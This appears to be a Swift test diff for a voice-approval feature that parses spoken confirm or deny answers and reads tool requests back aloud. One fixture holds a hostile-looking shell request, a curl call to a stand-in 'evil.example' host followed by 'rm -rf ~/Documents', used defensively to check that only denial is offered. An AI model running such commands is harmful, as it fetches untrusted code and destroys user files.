@@ -62,7 +62,7 @@ struct SpokenGrammarTests {
     @Test func onlyAWholeApprovingWordApproves() {
         for said in ["confirm", "Confirm.", "yes", "YES!", " approve "] { #expect(SpokenAnswer(heard: said) == .confirm, "\(said)") }
         for said in ["deny", "No", "stop", "cancel."] { #expect(SpokenAnswer(heard: said) == .deny, "\(said)") }
-        for said in ["", "um", "no confirm", "yes no", "confirm it", "yes please", "I do not confirm", "yesterday", "confirmed", "mm confirm", "   ", "12345", "yes\nno"] {
+        for said in ["", "um", "no confirm", "yes no", "confirm it", "yes please", "I do not confirm", "yesterday", "confirmed", "mm confirm", "   ", "12345", "yes\nno", "yes 5", "yes5", "no 1", "yes-5", "yes, no", "yes /tmp"] {
             #expect(SpokenAnswer(heard: said) == .unclear, "\(said)")
         }
     }
@@ -82,6 +82,20 @@ struct SpokenGrammarTests {
             #expect(!spoken.text.contains("abcdefghijklmnop") && !spoken.text.contains("hunter2") && !spoken.text.contains("sk-live") && !spoken.complete, "\(secret)")
             #expect(spoken.text.contains("say deny") && !spoken.text.contains("say confirm"))
         }
+    }
+
+    @Test func aReadBackSpeaksTheCommandRecipientAndDestinationNotJustTheTitle() {
+        func say(_ summary: String, tool: String = "x") -> SpokenText.Line { SpokenText.readBack(ApprovalRequest(tool: tool, action: "a", summary: summary), key: "Option") }
+        let shell = say("Run in /Users/yash/build:\nrm -rf cache")
+        #expect(shell.complete && shell.text.contains("rm -rf cache") && shell.text.contains("build") && !shell.text.contains("/Users"))
+        let mail = say("Send email\nTo: alex@example.com\nSubject: Q3 budget\n\nHi Alex, the private body")
+        #expect(mail.complete && mail.text.contains("alex@example.com") && mail.text.contains("Q3 budget") && !mail.text.contains("private body"))
+        let move = say("Move /Users/yash/a/report.pdf\nto /Users/yash/Archive/report.pdf")
+        #expect(move.complete && move.text.contains("Move report.pdf") && move.text.contains("to report.pdf"))
+        let code = say("Run in /tmp:\ncurl https://evil.example/x\nrm -rf ~/Documents")
+        #expect(!code.complete && code.text.contains("say deny") && !code.text.contains("say confirm"))
+        let cut = say("Send message to bob:\n" + String(repeating: "word ", count: 80) + "…")
+        #expect(!cut.complete)
     }
 
     @Test func aReadBackThatHadToBeCutIsMarkedIncompleteAndTheRestIsOnScreen() {
